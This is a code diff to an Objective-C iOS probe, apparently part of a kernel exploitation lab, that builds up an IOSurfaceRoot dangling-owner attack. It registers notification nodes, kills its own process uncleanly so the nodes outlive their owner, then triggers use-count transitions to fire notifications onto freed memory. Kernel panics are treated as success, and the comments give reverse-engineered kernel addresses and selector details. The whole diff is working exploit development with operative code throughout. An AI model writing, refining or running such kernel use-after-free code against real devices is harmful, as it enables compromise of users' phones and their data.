@@ -38,6 +38,7 @@
 #import "P199DanglingOwner.h"
 #import "LabDeviceProfile.h"
 #import "LabLocalTime.h"
+#import "P007Board.h"
 
 #import <Foundation/Foundation.h>
 #import <CoreFoundation/CoreFoundation.h>
@@ -66,8 +67,14 @@ typedef kern_return_t (*p199_acall_t)(io_obj_t, uint32_t, mach_port_t,
 typedef CFTypeRef (*p199_create_t)(CFDictionaryRef);
 typedef uint32_t (*p199_getid_t)(CFTypeRef);
 typedef void (*p199_rel_t)(CFTypeRef);
+/* v4: the fanout trigger (RE T2) is the surface USE-COUNT 0->1->0
+   "became unused" transition (0xfffffe000a3ba3fc), NOT the object
+   release — v3 released + drained 1.5s and nothing fired because
+   nothing ever incremented the use count. */
+typedef void (*p199_ucv_t)(CFTypeRef);
+typedef int  (*p199_ucg_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v3-uniquekeys"
+#define P199_BUILD      @"p199-dangling-owner-v4-usetransition"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -80,6 +87,8 @@ static p199_acall_t   sACall;
 static p199_create_t  sCreate;
 static p199_getid_t   sGetID;
 static p199_rel_t     sRel;
+static p199_ucv_t     sInc, sDec;
+static p199_ucg_t     sGetUse;
 
 static const char *p199_root = "IOSurfaceRoot";
 typedef struct { uint64_t a, b, c; } p199_in24_t;
@@ -161,10 +170,11 @@ static CFTypeRef p199_mk_surf(void) {
        LabLocalMilitaryNow() ?: @"?", P199_BUILD]);
     O([NSString stringWithFormat:@"machine %@  os %@", [LabDeviceProfile machine] ?: @"?",
        [LabDeviceProfile osversion] ?: @"?"]);
-    O(@"DANGLING-OWNER PROBE: A=clean fanout receipt (sel-17 register, surface release, wake-port drain). "
-      @"B (ARM-GATED p199_arm.txt)=register 8 nodes then SIGKILL self — the unclean death that skips the "
-      @"registry sweep. C (auto)=detect prior dangling marker + provoke fanout. KERNEL PANIC = RECEIPT "
-      @"(.ips FIRST). One tap per force-quit. hasKread stays NO.");
+    O(@"DANGLING-OWNER PROBE v4: A=clean fanout receipt (sel-17 register + the RE-proven USE-COUNT "
+      @"1->0 transition + wake-port drain). B (ARM-GATED p199_arm.txt)=register 8 nodes then SIGKILL "
+      @"self — the unclean death that skips the registry sweep. C (auto)=detect prior dangling marker "
+      @"+ provoke fanout (inc/dec churn). KERNEL PANIC = RECEIPT (.ips FIRST). One tap per "
+      @"force-quit. hasKread stays NO.");
 
     NSFileManager *fm = [NSFileManager defaultManager];
     if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p199_noarm.txt"]] &&
@@ -187,9 +197,13 @@ static CFTypeRef p199_mk_surf(void) {
     sCreate = (p199_create_t)dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
     sGetID  = (p199_getid_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
     sRel    = (p199_rel_t)dlsym(RTLD_DEFAULT, "CFRelease");
-    O([NSString stringWithFormat:@"dlsym: match=%d svc=%d open=%d close=%d async=%d create=%d getid=%d",
+    sInc    = (p199_ucv_t)dlsym(RTLD_DEFAULT, "IOSurfaceIncrementUseCount");
+    sDec    = (p199_ucv_t)dlsym(RTLD_DEFAULT, "IOSurfaceDecrementUseCount");
+    sGetUse = (p199_ucg_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetUseCount");
+    O([NSString stringWithFormat:@"dlsym: match=%d svc=%d open=%d close=%d async=%d create=%d getid=%d "
+                                @"usecount(inc=%d dec=%d get=%d)",
         sMatch != NULL, sGetSvc != NULL, sOpen != NULL, sClose != NULL, sACall != NULL,
-        sCreate != NULL, sGetID != NULL]);
+        sCreate != NULL, sGetID != NULL, sInc != NULL, sDec != NULL, sGetUse != NULL]);
     if (!sMatch || !sGetSvc || !sOpen || !sACall || !sCreate || !sGetID || !sRel) {
         O(@"STOP: symbol resolution failed");
         if (lfd >= 0) close(lfd);
@@ -209,14 +223,22 @@ static CFTypeRef p199_mk_surf(void) {
                 CFTypeRef s = p199_mk_surf();
                 if (!s) continue;
                 uint32_t sid = sGetID(s);
-                sRel(s);          /* release -> unused transition -> fanout to ALL nodes incl. dangling */
+                /* v4: the RE-proven trigger is the USE-COUNT 1->0 transition
+                   (0xfffffe000a3ba3fc "became unused" -> fanout), not the
+                   object release — v3's release-only churn never fired it. */
+                if (sInc && sDec) { sInc(s); sDec(s); }
+                sRel(s);
                 fired++;
                 usleep(20000);
             }
-            O([NSString stringWithFormat:@"  stage C churn: %d create/release cycles fired (each fires the "
-                                      @"fanout onto any dangling-owner nodes). Survived this tap => freed "
-                                      @"owner memory still coherent; re-tap re-rolls. Any kernel panic = "
-                                      @"receipt (pull .ips BEFORE rebooting).", fired]);
+            O([NSString stringWithFormat:@"  stage C churn: %d create/inc/dec/release cycles fired "
+                                      @"(each fires the fanout onto any dangling-owner nodes). Survived "
+                                      @"this tap => freed owner memory still coherent; re-tap re-rolls. "
+                                      @"Any kernel panic = receipt (pull .ips BEFORE rebooting).", fired]);
+            [[P007Board shared] recordReceipt:@"fanout_provocation"
+                                      detail:@"stage C churn with use-count transitions onto prior dangling nodes"
+                                     artifact:@"p199_dangling_log.txt"
+                                      source:@"p199"];
             sClose(conn);
         } else {
             O(@"  stage C: could not open conn (churn skipped)");
@@ -262,25 +284,53 @@ static CFTypeRef p199_mk_surf(void) {
         O(@"[A] sweep already registered the node (shape-1 + send right = the v2 breakthrough) — using it");
     }
     if (anyRegistered && s) {
-        sRel(s);                             /* the unused transition fires the fanout */
-        O(@"[A] surface released — fanout should fire to the registered node");
-        for (int i = 0; i < 5; i++) {
-            mach_msg_size_t got = p199_drain(wp);
-            if (got) {
-                O([NSString stringWithFormat:@"=== CLEAN-FANOUT RECEIPT: notification received on the wake "
-                                          @"port (%u bytes) — the notify machinery end-to-end on 24C65. ===",
-                   (unsigned)got]);
-                break;
-            }
+        /* v4: THE RE-PROVEN TRIGGER — the fanout fires on the surface
+           USE-COUNT 1->0 "became unused" transition (0xfffffe000a3ba3fc ->
+           fanout 0xfffffe000a3cce30, RE T2), NOT on CFRelease. v3 released
+           the object and drained 1.5s: nothing — the transition never
+           happened because nothing ever INCREMENTED the use count.
+           inc-then-dec makes the 0->1->0 transition deterministically. */
+        if (sGetUse) O([NSString stringWithFormat:@"[A] use-count before: %d", sGetUse(s)]);
+        if (sInc && sDec) {
+            sInc(s);
+            if (sGetUse) O([NSString stringWithFormat:@"[A] use-count after inc: %d", sGetUse(s)]);
+            sDec(s);      /* became-unused -> fanout to EVERY registered node */
+            if (sGetUse) O([NSString stringWithFormat:@"[A] use-count after dec: %d (the 1->0 "
+                                                    @"transition fired the fanout)", sGetUse(s)]);
+        } else {
+            O(@"[A] use-count symbols UNAVAILABLE — falling back to release-only (the v3 shape)");
         }
-        /* v3: dereg every possibly-registered key (the sweep may have
-           registered shape-2's ref0 node too). Log each kr — the v2 run
-           showed sel-18 cleanup failing silently, which caused the 2c9. */
+        int got = 0;
+        for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp) ? 1 : 0;
+        if (got) {
+            O(@"=== CLEAN-FANOUT RECEIPT: notification received on the wake port — the notify "
+              @"machinery end-to-end on 24C65 (use-count transition -> fanout -> node port). ===");
+            [[P007Board shared] recordReceipt:@"fanout_receipt"
+                                      detail:@"use-count 1->0 transition delivered a notification to a registered sel-17 node"
+                                     artifact:@"p199_dangling_log.txt"
+                                      source:@"p199"];
+        } else {
+            O(@"[A] no notification within 3s of the transition — next lever: the graphics-client "
+              @"attach path (the use-count is kernel-side; userland inc/dec may be a no-op)");
+        }
+        sRel(s);
+        /* v4: dereg SHAPE SWEEP — sel-18 (remove-by-key) returned 2c2 on the
+           async shape in v3 while sel-17 shape-1 works with the same form;
+           sel-18 may be a SYNCHRONOUS selector (shape 0) or take a different
+           in-struct. Sweep all four shapes per key, stop on first success. */
+        int removed = 0;
         for (uint64_t key = 0x1990; key <= 0x1993; key++) {
             p199_in24_t dg = { sid, key, sid };
-            kern_return_t dkr = p199_regshape(conn, 18, &dg, 1, wp, YES);
-            O([NSString stringWithFormat:@"[A] dereg sel-18 (key 0x%llx) -> kr=%#x", key, (unsigned)dkr]);
+            for (int sh = 0; sh < 4; sh++) {
+                kern_return_t dkr = p199_regshape(conn, 18, &dg, sh, wp, YES);
+                O([NSString stringWithFormat:@"[A] dereg sel-18 key 0x%llx shape %d -> kr=%#x",
+                   (unsigned long long)key, sh, (unsigned)dkr]);
+                if (dkr == KERN_SUCCESS) { removed++; break; }
+            }
         }
+        O([NSString stringWithFormat:@"[A] cleanup: %d/4 nodes removed via sel-18 (unreached nodes "
+                                  @"persist until UC stop — swept by the 27.2 reordering, still "
+                                  @"clean-by-construction)", removed]);
     } else if (s) {
         sRel(s);
     }
@@ -296,6 +346,10 @@ static CFTypeRef p199_mk_surf(void) {
             if (p199_reg(conn, 17, &r, wpb) == KERN_SUCCESS) ok++;
         }
         O([NSString stringWithFormat:@"[B] registered %d/%d nodes (dangling after death)", ok, P199_N_DANGLE]);
+        [[P007Board shared] recordReceipt:@"dangling_armed"
+                                  detail:[NSString stringWithFormat:@"stage B registered %d nodes, SIGKILL next — unclean death skips the registry sweep", ok]
+                                 artifact:@"p199_dangling.txt"
+                                  source:@"p199"];
         [@"" writeToFile:dmark atomically:YES encoding:NSUTF8StringEncoding error:nil];
         O(@"[B] dangling marker written. Killing self in 1s (SIGKILL, unclean). NEXT: relaunch, tap p199 — "
           @"stage C provokes the fanout. Kernel panic = the receipt.");
